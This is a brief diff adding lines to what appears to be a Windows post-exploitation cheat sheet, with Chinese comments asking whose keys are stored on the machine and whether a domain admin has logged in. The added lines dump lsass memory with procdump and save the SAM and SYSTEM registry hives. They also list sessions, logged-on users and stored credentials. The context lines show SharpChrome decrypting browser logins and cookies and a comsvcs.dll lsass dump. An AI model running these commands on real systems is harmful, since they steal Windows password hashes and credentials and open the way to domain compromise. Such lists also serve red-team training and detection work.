@@ -151,6 +151,16 @@ Invoke-SessionGopher -Thorough
 .\SharpChrome.exe logins|cookies|statekeys /unprotect
 
 rundll32 C:\windows\system32\comsvcs.dll, MiniDump [lsass pid] C:\lsass.dmp full
+
+# ② 这台机器上存了谁的钥匙
+procdump64.exe -accepteula -ma lsass.exe C:\temp\lsass.dmp
+reg save HKLM\SAM C:\temp\sam.save
+reg save HKLM\SYSTEM C:\temp\system.save
+
+# ③ 有没有域管登录过
+net session
+query user
+cmdkey /list
 ```
 ###### Windows Autologon
 ```
